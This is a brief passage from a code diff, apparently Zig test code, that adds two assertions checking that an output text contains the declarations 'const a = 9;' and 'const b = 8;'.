+    try testing.expect(std.mem.indexOf(u8, res.text, "const a = 9;") != null);
+    try testing.expect(std.mem.indexOf(u8, res.text, "const b = 8;") != null);
+}
